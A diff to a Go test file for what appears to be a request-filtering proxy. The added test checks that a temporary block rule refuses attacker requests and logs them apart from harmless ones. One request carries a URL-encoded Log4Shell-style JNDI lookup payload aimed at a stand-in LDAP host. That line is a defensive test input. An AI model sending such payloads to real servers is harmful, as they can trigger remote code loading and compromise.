@@ -233,3 +233,40 @@ func TestUnreadableBodyCannotSkipTheRules(t *testing.T) {
 		t.Errorf("ordinary: %d", w.Code)
 	}
 }
+
+// Whether those whom a temporary rule refuses are attackers has to show in the
+// log, or two unknown ones would look like honest visitors.
+func TestAttackRulesLookAtWhatATemporaryRuleRefuses(t *testing.T) {
+	t.Parallel()
+	for _, mode := range []string{"shadow", "score"} {
+		p, _ := setup(t, shop, func(c *config.Config) { c.Backstop.Mode = mode })
+		pol := policy.Default()
+		pol.Version = 5
+		pol.Temporary = []policy.Pattern{{ID: "p1", Signs: policy.Groups(features.Dollar | features.Brace), Mode: policy.Block, Expires: p.now().Add(time.Hour)}}
+		b, _ := json.Marshal(pol)
+		os.WriteFile(p.policyPath(), b, 0o600)
+		if err := p.Reload(); err != nil {
+			t.Fatal(err)
+		}
+		if w := do(p, "GET", "/search?q=%24%7Bjndi:ldap://x.example/a%7D", attacker, ""); w.Code != 403 {
+			t.Fatalf("%s: %d", mode, w.Code)
+		}
+		do(p, "GET", "/search?q=it+costs+%245+%7Breally%7D", "192.0.2.9", "")
+		p.Close()
+		attacked, honest := false, false
+		segs, _ := events.Finished(p.cfg.DataDir + "/events")
+		for _, seg := range segs {
+			events.Read(p.cfg.DataDir+"/events/"+seg, func(e *events.Event) bool {
+				attacked = attacked || (e.Action == "baseline" && e.Checked && len(e.Rules) > 0)
+				honest = honest || (e.Action == "baseline" && e.Checked && len(e.Rules) == 0)
+				return true
+			})
+		}
+		if !attacked || !honest {
+			t.Errorf("%s: attack noted %t, harmless one noted %t", mode, attacked, honest)
+		}
+		if got := stageOf(p, attacker); got != 1 { // charged for the refusal, and not once more
+			t.Errorf("%s: stage %d after a single request", mode, got)
+		}
+	}
+}
